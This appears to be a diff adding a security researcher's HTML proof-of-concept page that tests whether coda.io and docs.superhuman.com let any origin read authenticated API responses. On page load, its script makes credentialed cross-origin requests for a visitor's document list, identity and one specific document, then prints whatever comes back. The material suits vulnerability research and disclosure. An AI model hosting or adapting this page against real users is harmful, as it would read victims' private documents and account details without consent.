@@ -1,0 +1,26 @@
+<!DOCTYPE html>
+<html><head><meta charset="utf-8"><title>CORS PoC - Coda</title></head>
+<body>
+<h1>CORS PoC - Coda / Superhuman Docs</h1>
+<p>Tests whether coda.io / docs.superhuman.com reflect an arbitrary Origin AND allow credentials on authenticated responses. If a fetch returns a readable response cross-origin, any website can read the victim's Coda docs.</p>
+<pre id="result">RUNNING...</pre>
+<script>
+async function t(label, url) {
+  try {
+    const r = await fetch(url, {credentials:'include', mode:'cors'});
+    const text = await r.text();
+    return label + ': HTTP ' + r.status + ' | readable body (first 200 chars): ' + text.slice(0,200);
+  } catch(e) {
+    return label + ': FETCH FAILED (' + e.name + ': ' + e.message + ')';
+  }
+}
+(async function(){
+  const out = [];
+  out.push(await t('coda.io /apis/v1/docs', 'https://coda.io/apis/v1/docs'));
+  out.push(await t('coda.io /apis/v1/whoami', 'https://coda.io/apis/v1/whoami'));
+  out.push(await t('docs.superhuman.com own-doc packs (internalAppApi)', 'https://docs.superhuman.com/internalAppApi/documents/dP-bQ1GMBtf/packs'));
+  out.push(await t('docs.superhuman.com /apis/v1/docs own doc', 'https://docs.superhuman.com/apis/v1/docs/dP-bQ1GMBtf'));
+  document.getElementById('result').textContent = out.join('\n\n');
+})();
+</script>
+</body></html>
